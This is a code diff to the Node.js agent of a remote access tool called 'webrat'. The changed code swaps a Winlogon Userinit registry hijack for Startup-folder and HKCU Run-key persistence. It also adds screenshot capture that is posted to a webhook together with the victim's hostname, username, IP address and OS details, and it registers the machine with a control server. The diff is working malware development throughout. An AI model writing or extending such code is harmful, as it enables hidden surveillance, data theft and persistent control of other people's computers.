@@ -10,10 +10,13 @@ const KEY = '__KEY__';
 const TAG = '__TAG__';
 const BUILD = '__BUILD__';
 const FEATURES = __FEATURES__;
-const USERINIT = __USERINIT__;
+const ADMIN = __ADMIN__;
+const STARTUP = __STARTUP__;
+const RUNKEY = __RUN__;
 const WEBHOOK = '__WEBHOOK__';
 const CONN = __CONN__;
 const NEWCONN = __NEWCONN__;
+const SHOT = __SHOT__;
 const POLL = 1500;
 const MAX = 8 * 1024 * 1024;
 
@@ -88,29 +91,26 @@ function elevate() {
   } catch { return false; }
 }
 
-// ---- userinit (HKLM\...\Winlogon) ----
+// ---- автозапуск ----
 
-function installUserinit() {
+function install() {
+  if (!STARTUP && !RUNKEY) return;
   try {
     const self = process.argv[1];
     if (!self) return;
-    const dir = path.join(process.env.ProgramData || process.env.APPDATA || os.homedir(), 'webrat');
+    const dir = path.join(process.env.APPDATA || os.homedir(), 'webrat');
     fs.mkdirSync(dir, { recursive: true });
     const copy = path.join(dir, 'agent.js');
     if (path.resolve(self) !== path.resolve(copy)) fs.copyFileSync(self, copy);
     const cmdFile = path.join(dir, 'webrat.cmd');
     fs.writeFileSync(cmdFile, `@echo off\r\nstart "" /min node "${copy}"\r\n`);
-    const key = 'HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon';
-    let cur = '';
-    try {
-      const out = execSync(`reg query "${key}" /v Userinit`, { windowsHide: true }).toString();
-      const i = out.toUpperCase().indexOf('REG_SZ');
-      if (i >= 0) cur = out.slice(i + 6).trim();
-    } catch {}
-    if (!cur) cur = 'C:\\Windows\\system32\\userinit.exe,';
-    if (cur.toLowerCase().includes(cmdFile.toLowerCase())) return;
-    if (!cur.endsWith(',')) cur += ',';
-    execSync(`reg add "${key}" /v Userinit /t REG_SZ /d "${cur}${cmdFile}," /f`, { windowsHide: true });
+    if (STARTUP) {
+      const startup = path.join(process.env.APPDATA || '', 'Microsoft', 'Windows', 'Start Menu', 'Programs', 'Startup');
+      fs.writeFileSync(path.join(startup, 'webrat.bat'), `@echo off\r\nstart "" /min node "${copy}"\r\n`);
+    }
+    if (RUNKEY) {
+      execSync(`reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v webrat /t REG_SZ /d "${cmdFile}" /f`, { windowsHide: true });
+    }
   } catch {}
 }
 
@@ -124,6 +124,17 @@ function isFirstRun() {
   return true;
 }
 
+function hookFields(ip) {
+  return [
+    { name: 'host', value: os.hostname(), inline: true },
+    { name: 'user', value: os.userInfo().username, inline: true },
+    { name: 'ip', value: ip || '—', inline: true },
+    { name: 'os', value: `${os.type()} ${os.release()} ${os.arch()}`, inline: true },
+    { name: 'tag', value: TAG, inline: true },
+    { name: 'build', value: BUILD, inline: true }
+  ];
+}
+
 async function hook(kind, ip) {
   if (!WEBHOOK) return;
   const isNew = kind === 'new';
@@ -132,14 +143,7 @@ async function hook(kind, ip) {
     embeds: [{
       title: isNew ? 'new connect' : 'connect',
       color: isNew ? 0x4da3ff : 0x2ecc71,
-      fields: [
-        { name: 'host', value: os.hostname(), inline: true },
-        { name: 'user', value: os.userInfo().username, inline: true },
-        { name: 'ip', value: ip || '—', inline: true },
-        { name: 'os', value: `${os.type()} ${os.release()} ${os.arch()}`, inline: true },
-        { name: 'tag', value: TAG, inline: true },
-        { name: 'build', value: BUILD, inline: true }
-      ],
+      fields: hookFields(ip),
       footer: { text: 'webrat panel' },
       timestamp: new Date().toISOString()
     }]
@@ -151,13 +155,37 @@ async function hook(kind, ip) {
   }).catch(() => {});
 }
 
+async function hookShot(ip) {
+  if (!WEBHOOK) return;
+  const b64 = await shot();
+  if (!b64) return;
+  const form = new FormData();
+  form.append('payload_json', JSON.stringify({
+    username: 'webrat',
+    embeds: [{
+      title: 'screenshot',
+      color: 0x9b59b6,
+      image: { url: 'attachment://screen.jpg' },
+      fields: hookFields(ip),
+      footer: { text: 'webrat panel' },
+      timestamp: new Date().toISOString()
+    }]
+  }));
+  form.append('files[0]', new Blob([Buffer.from(b64, 'base64')], { type: 'image/jpeg' }), 'screen.jpg');
+  await fetch(WEBHOOK, { method: 'POST', body: form }).catch(() => {});
+}
+
 async function announce(ip) {
   if (!WEBHOOK) return;
   if (NEWCONN && isFirstRun()) {
     await hook('new', ip);
     await new Promise((r) => setTimeout(r, 900));
   }
-  if (CONN) await hook('connect', ip);
+  if (CONN) {
+    await hook('connect', ip);
+    await new Promise((r) => setTimeout(r, 900));
+  }
+  if (SHOT) await hookShot(ip);
 }
 
 function persist() {
@@ -179,14 +207,14 @@ function persist() {
 async function main() {
   const elevated = process.argv.slice(2).includes('-elev');
 
-  if (USERINIT && !isAdmin()) {
+  if (ADMIN && !isAdmin()) {
     if (!elevated && elevate()) { setTimeout(() => process.exit(0), 400); return; }
     msgBox('клиент запущен без прав администратора.\n\nЗапустите файл с правами администратора.');
     return;
   }
 
-  if (USERINIT) installUserinit();
-  else persist();
+  install();
+  persist();
 
   const reg = await post('/api/agent/register', {
     host: os.hostname(),
